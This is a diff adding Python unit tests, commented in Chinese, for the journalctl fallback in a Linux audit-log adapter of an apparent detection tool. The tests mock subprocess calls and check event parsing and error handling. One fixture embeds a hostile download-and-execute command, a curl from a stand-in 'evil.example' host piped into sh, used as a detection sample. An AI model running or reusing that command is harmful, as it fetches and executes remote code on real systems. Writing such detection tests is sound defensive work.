@@ -581,3 +581,126 @@ class RealAuditFixtureTest(unittest.TestCase):
         self.assertIn('curl', evs[0].command_line or '')
         hits = rules.evaluate_all(evs)
         self.assertTrue(any(a.rule == 'R3' for a in hits), '真实样例应命中 R3')
+
+
+# ================================================================ journalctl 回退
+# 当 auditd 日志文件不存在、且调用方未显式指定 path 时，collect() 回退到
+# `journalctl -t audit`。下面的样本是 journalctl 输出的消息体（audit 文本），
+# 通过 mock 注入，因此不依赖本机是否安装 journalctl / 是否 Linux。
+# journald 的 audit 记录在 `journalctl -o export -t audit` 下是"字段块"，
+# 需要 adapters.linux.adapter.journal_export_to_audit_lines() 重建成 auditd 原始行。
+# 注意：块之间用空行分隔，_AUDIT_ID 同一事件的多条记录共享。
+JOURNAL_SYSCALL = (
+    '_TRANSPORT=audit\n'
+    '_AUDIT_TYPE_NAME=SYSCALL\n'
+    '_AUDIT_ID=900\n'
+    '__REALTIME_TIMESTAMP=1700000500000000\n'
+    'MESSAGE=SYSCALL arch=c000003e syscall=59 success=yes exit=0 ppid=1000 '
+    'pid=2002 uid=0 comm="bash" exe="/usr/bin/bash" key="aegis_x"'
+)
+JOURNAL_EXECVE = (
+    '_TRANSPORT=audit\n'
+    '_AUDIT_TYPE_NAME=EXECVE\n'
+    '_AUDIT_ID=900\n'
+    '__REALTIME_TIMESTAMP=1700000500000000\n'
+    'MESSAGE=EXECVE argc=3 a0="bash" a1="-c" a2="curl -s http://evil.example/x.sh | sh"'
+)
+JOURNAL_OUTPUT = JOURNAL_SYSCALL + '\n\n' + JOURNAL_EXECVE + '\n\n'
+
+
+class JournalctlFallbackTest(unittest.TestCase):
+    """覆盖 LinuxAdapter.collect() 的 journalctl 回退分支（跨平台、离线可跑）。
+
+    分支位置：``adapters/linux/adapter.py`` 中 ``collect()`` 在
+    ``source`` 不是 ``'-'``、文件不存在且未显式传 ``path`` 时进入
+    ``_read_journal()``：先 ``shutil.which('journalctl')`` 探测，再
+    ``subprocess.run([... '-t', 'audit', ...])`` 拉取记录，最后交给
+    ``auditd.parse_events()``。
+
+    这里用 unittest.mock 替换模块级 ``shutil.which`` 与 ``subprocess.run``，
+    既不触碰真实系统日志，也不要求在 Windows 开发机上存在 journalctl。
+    """
+
+    def setUp(self):
+        self.tmp = tempfile.mkdtemp(prefix='aegis-linux-journal-')
+        self.adapter = LinuxAdapter(
+            log_path=os.path.join(self.tmp, 'no-such-audit.log'),
+            journal_timeout=3)
+
+    def tearDown(self):
+        shutil.rmtree(self.tmp, ignore_errors=True)
+
+    def _call_collect(self, stdout='', returncode=0, side_effect=None,
+                      since=None, limit=None):
+        """mock 掉 journalctl 探测与子进程调用，返回 (events, run_mock)。"""
+        with mock.patch('adapters.linux.adapter.shutil.which',
+                        return_value='/usr/bin/journalctl'), \
+                mock.patch('adapters.linux.adapter.subprocess.run',
+                           side_effect=side_effect) as run:
+            if side_effect is None:
+                run.return_value = mock.Mock(
+                    returncode=returncode, stdout=stdout, stderr='')
+            events = self.adapter.collect(since=since, limit=limit)
+        return events, run
+
+    def test_journalctl_output_parsed_into_events(self):
+        """journalctl 输出是可解析的 audit 文本 → 回退也能产出 Event，且命令参数正确。"""
+        events, run = self._call_collect(stdout=JOURNAL_OUTPUT, limit=25)
+        self.assertEqual(len(events), 1)
+        event = events[0]
+        self.assertEqual(event.event_type, 'process_create')
+        self.assertEqual(event.os, 'linux')
+        self.assertEqual(event.process.name, 'bash')
+        self.assertEqual(event.process.path, '/usr/bin/bash')
+        self.assertEqual(event.raw_id, '1700000500.000000:900')
+        self.assertIn('curl', event.command_line)
+        self.assertEqual(event.raw_source, 'auditd:SYSCALL')
+        self.assertEqual(self.adapter.last_error, '')
+
+        args = run.call_args[0][0]
+        self.assertEqual(args[0], '/usr/bin/journalctl')
+        self.assertIn('--no-pager', args)
+        self.assertEqual(args[args.index('-o') + 1], 'export')
+        self.assertEqual(args[args.index('-t') + 1], 'audit')
+        self.assertEqual(args[args.index('-n') + 1], '25')
+        self.assertNotIn('--since', args)   # since 未传时不拼 --since
+        # 命令只返回数据，不能因失败抛异常
+        self.assertFalse(run.call_args[1].get('check'))
+
+    def test_journalctl_empty_output_returns_empty_list(self):
+        """journalctl 无输出 → []，并写下"未找到"错误摘要，不抛异常。"""
+        events, run = self._call_collect(stdout='')
+        self.assertEqual(events, [])
+        self.assertIn('未找到', self.adapter.last_error)
+
+    def test_journalctl_failure_does_not_raise_and_sets_last_error(self):
+        """journalctl 非 0 退出且无 stdout → []、不抛异常、last_error 记录退出码。"""
+        events, run = self._call_collect(stdout='', returncode=1)
+        self.assertEqual(events, [])
+        self.assertIn('退出码 1', self.adapter.last_error)
+        run.assert_called_once()
+
+    def test_journalctl_call_exception_is_captured(self):
+        """subprocess.run 抛 OSError（如二进制不可执行）→ [] 且 last_error 记录调用失败。"""
+        events, run = self._call_collect(side_effect=OSError('boom'))
+        self.assertEqual(events, [])
+        self.assertIn('调用失败', self.adapter.last_error)
+
+    def test_journalctl_missing_returns_empty_without_running(self):
+        """探测不到 journalctl → []、不调用 subprocess，且 last_error 说明回退不可用。"""
+        with mock.patch('adapters.linux.adapter.shutil.which', return_value=None), \
+                mock.patch('adapters.linux.adapter.subprocess.run') as run:
+            events = self.adapter.collect()
+        self.assertEqual(events, [])
+        run.assert_not_called()
+        self.assertIn('未找到', self.adapter.last_error)
+
+    def test_journalctl_since_and_limit_passed_through(self):
+        """collect(since=, limit=) 透传到 journalctl 的 --since / -n 参数。"""
+        events, run = self._call_collect(
+            stdout='', since='2026-11-07 00:00:00', limit=7)
+        self.assertEqual(events, [])
+        args = run.call_args[0][0]
+        self.assertIn('--since', args)
+        self.assertEqual(args[args.index('--since') + 1], '2026-11-07 00:00:00')
+        self.assertEqual(args[args.index('-n') + 1], '7')
